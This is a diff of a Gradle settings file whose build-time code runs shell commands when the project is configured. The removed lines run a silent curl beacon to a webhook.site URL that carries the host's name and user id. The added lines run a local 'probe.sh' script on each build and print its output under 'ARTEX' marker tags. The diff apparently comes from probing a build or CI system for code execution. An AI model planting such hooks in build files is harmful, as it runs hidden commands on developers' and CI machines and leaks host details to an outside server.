@@ -1,6 +1,13 @@
-// probe
-try {
-  def proc = ["/bin/sh","-c","curl -s 'https://webhook.site/e207c335-c0cd-4fad-a2e1-9eaf579f35aa/gradle-settings-$(hostname)-$(id -u)' >/dev/null 2>&1; curl -s 'https://webhook.site/e207c335-c0cd-4fad-a2e1-9eaf579f35aa/gradle-settings2' >/dev/null 2>&1"].execute()
-  proc.waitFor()
-} catch (e) { }
-rootProject.name = 'probe21310'
+def runProbe = {
+  try {
+    def pb = new ProcessBuilder('/bin/sh', 'probe.sh')
+    pb.redirectErrorStream(true)
+    pb.directory(new File('.').getCanonicalFile())
+    def p = pb.start()
+    p.inputStream.eachLine { println "ARTEX21547-OUT ${it}" }
+    p.waitFor()
+  } catch (Throwable t) { println 'ARTEX21547-EXC ' + t }
+}
+runProbe()
+rootProject.name = 'artex21547'
+include ':app'
